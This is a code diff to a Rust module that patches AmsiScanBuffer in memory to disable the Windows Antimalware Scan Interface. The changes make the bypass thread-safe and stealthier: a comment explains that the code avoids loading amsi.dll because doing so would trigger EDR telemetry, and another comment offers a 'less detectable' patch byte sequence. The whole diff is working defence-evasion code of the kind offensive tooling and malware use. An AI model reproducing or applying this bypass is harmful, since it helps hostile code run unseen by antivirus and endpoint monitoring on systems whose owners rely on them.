@@ -30,7 +30,7 @@ use log::{info, warn, error, debug};
 #[cfg(target_os = "windows")]
 use winapi::shared::minwindef::{LPVOID, DWORD, FALSE};
 #[cfg(target_os = "windows")]
-use winapi::um::libloaderapi::{LoadLibraryA, GetProcAddress, GetModuleHandleA};
+use winapi::um::libloaderapi::{GetProcAddress, GetModuleHandleA};
 #[cfg(target_os = "windows")]
 use winapi::um::memoryapi::{VirtualProtect, WriteProcessMemory};
 #[cfg(target_os = "windows")]
@@ -59,13 +59,13 @@ pub enum AmsiBypassResult {
     AlreadyBypassed,
 }
 
-/// Static flag to track if bypass is already applied
-static mut AMSI_BYPASSED: bool = false;
+/// Atomic flag to track if bypass is already applied (thread-safe)
+static AMSI_BYPASSED: std::sync::atomic::AtomicBool = std::sync::atomic::AtomicBool::new(false);
 
 /// Check if AMSI bypass has been applied
 pub fn is_bypassed() -> bool {
     #[cfg(target_os = "windows")]
-    unsafe { AMSI_BYPASSED }
+    { AMSI_BYPASSED.load(std::sync::atomic::Ordering::Relaxed) }
     
     #[cfg(not(target_os = "windows"))]
     true // Non-Windows doesn't have AMSI
@@ -85,7 +85,7 @@ pub fn is_bypassed() -> bool {
 pub fn apply_amsi_bypass() -> AmsiBypassResult {
     unsafe {
         // Check if already bypassed
-        if AMSI_BYPASSED {
+        if AMSI_BYPASSED.load(std::sync::atomic::Ordering::Relaxed) {
             debug!("[AMSI] Bypass already applied");
             return AmsiBypassResult::AlreadyBypassed;
         }
@@ -103,16 +103,16 @@ pub fn apply_amsi_bypass() -> AmsiBypassResult {
         // Alternative patch (less detectable - just returns 0/success):
         // let patch: [u8; 3] = [0x31, 0xC0, 0xC3]; // xor eax, eax; ret
 
-        // Load amsi.dll if not already loaded
+        // Check if amsi.dll is already loaded in the process
+        // IMPORTANT: Do NOT LoadLibraryA("amsi.dll") if it's not loaded!
+        // Loading it ourselves would ACTIVATE AMSI on systems where it's not running,
+        // and the DLL load event triggers EDR telemetry
         let dll_name = CString::new("amsi.dll").unwrap();
-        let mut dll_handle = GetModuleHandleA(dll_name.as_ptr());
+        let dll_handle = GetModuleHandleA(dll_name.as_ptr());
         
         if dll_handle.is_null() {
-            dll_handle = LoadLibraryA(dll_name.as_ptr());
-            if dll_handle.is_null() {
-                debug!("[AMSI] amsi.dll not loaded and couldn't be loaded - AMSI not present");
-                return AmsiBypassResult::AmsiNotLoaded;
-            }
+            debug!("[AMSI] amsi.dll not loaded  AMSI not active, bypass not needed");
+            return AmsiBypassResult::AmsiNotLoaded;
         }
 
         // Get address of AmsiScanBuffer
@@ -171,8 +171,8 @@ pub fn apply_amsi_bypass() -> AmsiBypassResult {
             &mut temp_protect,
         );
 
-        AMSI_BYPASSED = true;
-        info!("[AMSI] ✓ AmsiScanBuffer patched successfully!");
+        AMSI_BYPASSED.store(true, std::sync::atomic::Ordering::Relaxed);
+        info!("[AMSI]  AmsiScanBuffer patched successfully!");
         AmsiBypassResult::Success
     }
 }
